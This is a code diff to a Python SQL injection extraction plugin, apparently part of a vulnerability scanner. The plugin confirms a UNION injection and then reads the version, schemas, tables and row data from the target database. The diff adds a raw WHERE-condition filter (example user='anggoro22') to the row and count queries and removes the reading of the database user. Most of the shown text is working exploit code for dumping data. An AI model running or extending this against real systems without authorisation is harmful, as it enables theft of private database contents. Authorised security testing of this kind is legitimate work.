@@ -6,17 +6,20 @@ nothing, so only the injected row renders.
 
 Responses are compared by content similarity, never by byte length.
 
-Four scopes, picked by environment:
+Scopes, picked by environment:
   XHG_SQLI_TABLE  dump only these; "tabel", "skema.tabel", optional ":kolom,kolom"
+  XHG_SQLI_WHERE  a raw condition, as in user='anggoro22'
   XHG_SQLI_LIST   list schemas, tables and columns only, no rows
   XHG_SQLI_ALL    walk every schema, capped
   (none)          current schema, twelve tables
 XHG_SQLI_ROWS sets the row count per table.
 
+The condition applies to the count as well as to the rows, so the reported total
+already reflects the filter.
+
 Every expression carrying its own FROM is wrapped in parentheses, because FROM
 belongs to the SELECT and not to CONCAT. Every read is traced with its length,
-and a failed read is traced with its status, so an empty result can be told from
-a refused request.
+and a failed read with its status.
 """
 
 from __future__ import annotations
@@ -76,6 +79,11 @@ def _all_mode() -> bool:
 
 def _list_mode() -> bool:
     return bool(_env("XHG_SQLI_LIST"))
+
+
+def _where() -> str:
+    raw = _env("XHG_SQLI_WHERE")
+    return (" WHERE " + raw) if raw else ""
 
 
 def _row_limit() -> int:
@@ -192,7 +200,7 @@ class SqliDump(PocPlugin):
     id = "poc.sqli_dump"
     name = "SQL injection (extraction)"
     description = "Confirms the break, then reads version, schema, tables and rows."
-    version = "2.1.0"
+    version = "2.2.0"
     order = 42
     needs = ("crawl",)
 
@@ -359,20 +367,24 @@ class SqliDump(PocPlugin):
         if not columns or limit <= 0:
             return lines
         picked = ["`" + item + "`" for item in columns[:6]]
+        where = _where()
         for offset in range(limit):
             row = read("(SELECT CONCAT_WS(0x7c," + ",".join(picked) + ") FROM "
-                       f"`{schema}`.`{table}` LIMIT {offset},1)")
+                       f"`{schema}`.`{table}`{where} LIMIT {offset},1)")
             if not row:
                 break
             lines.append("  " + row)
         return lines
 
+    def _count(self, read, schema: str, table: str) -> str:
+        return read(f"(SELECT COUNT(*) FROM `{schema}`.`{table}`{_where()})")
+
     def _walk_selected(self, read, report: list, wanted: list, schema: str) -> None:
         for want_schema, table, columns in wanted:
             target_schema = want_schema or schema
-            count = read(f"(SELECT COUNT(*) FROM `{target_schema}`.`{table}`)")
+            count = self._count(read, target_schema, table)
             if count in ("", "0") and want_schema and want_schema != schema:
-                alternate = read(f"(SELECT COUNT(*) FROM `{schema}`.`{table}`)")
+                alternate = self._count(read, schema, table)
                 if alternate not in ("", "0"):
                     target_schema, count = schema, alternate
             cols = columns or self._columns_of(read, target_schema, table)
@@ -469,8 +481,6 @@ class SqliDump(PocPlugin):
 
         version = read("@@version") or read("VERSION()")
         schema = read("DATABASE()")
-        user = (read("USER()") or read("CURRENT_USER()")
-                or read("SUBSTRING_INDEX(USER(),0x40,1)"))
 
         scope = "current"
         if _wanted():
@@ -484,8 +494,9 @@ class SqliDump(PocPlugin):
                   f"quote     : {quote_char or 'none'}", f"comment   : {comment}",
                   f"signal    : {mode}", f"columns   : {width}",
                   f"text col  : {index}", f"version   : {version}",
-                  f"database  : {schema}", f"user      : {user}",
-                  f"scope     : {scope}", f"rows      : {_row_limit()}", ""]
+                  f"database  : {schema}", f"scope     : {scope}",
+                  f"filter    : {_env('XHG_SQLI_WHERE') or '-'}",
+                  f"rows      : {_row_limit()}", ""]
 
         wanted = _wanted()
         if wanted:
@@ -511,8 +522,8 @@ class SqliDump(PocPlugin):
             description=f"Parameter '{name}' is concatenated into the query. "
                         f"A UNION ALL with {width} column(s) renders, and column "
                         f"{index} returns text, so the result set is readable.",
-            impact=f"Backend {version or 'database'} as {user or 'the app user'}, "
-                   f"schema {schema or '?'}, scope {scope}.",
+            impact=f"Backend {version or 'database'}, schema {schema or '?'}, "
+                   f"scope {scope}.",
             remediation="Use prepared statements for every parameter and drop "
                         "the driver error output from production responses.",
             cwe="CWE-89", owasp="A03:2021", tags=["sqli", "union", "extraction"])
